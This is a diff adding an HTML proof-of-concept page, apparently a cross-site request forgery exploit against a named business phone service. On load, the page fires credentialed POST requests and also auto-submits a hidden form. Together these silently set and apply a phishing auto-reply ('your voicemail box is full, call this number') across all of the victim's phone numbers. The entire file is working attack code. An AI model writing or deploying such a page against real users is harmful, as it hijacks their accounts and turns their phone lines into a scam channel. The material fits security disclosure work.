@@ -1,0 +1,37 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>poc</title></head>
+<body>
+<script>
+(function () {
+  var nuui  = 'https://nuui.us.grasshopper.com';
+  var text  = 'Security notice: your voicemail box is full. Call +1-555-0100 to restore service.';
+  var body  = 'message=' + encodeURIComponent(text) + '&callerPeriod=';
+
+  function post(path) {
+    return fetch(nuui + path, {
+      method: 'POST',
+      mode: 'no-cors',                 // simple, same-site, sends cookies
+      credentials: 'include',          // attach .GRASSHOPPERAUTH
+      headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+      body: body
+    });
+  }
+
+  post('/InstantResponse/SaveMessage');
+  post('/InstantResponse/ApplyAutoReplyConfigToAllNumbers');
+})();
+</script>
+
+<!-- Fallback: a plain same-site form POST (no CORS, no preflight) -->
+<form id="csrf"
+      action="https://nuui.us.grasshopper.com/InstantResponse/ApplyAutoReplyConfigToAllNumbers"
+      method="POST" target="sink" style="display:none">
+  <input type="hidden" name="message"
+         value="Security notice: your voicemail box is full. Call +1-555-0100 to restore service.">
+  <input type="hidden" name="callerPeriod" value="">
+</form>
+<iframe name="sink" style="display:none"></iframe>
+<script>document.getElementById('csrf').submit();</script>
+</body>
+</html>
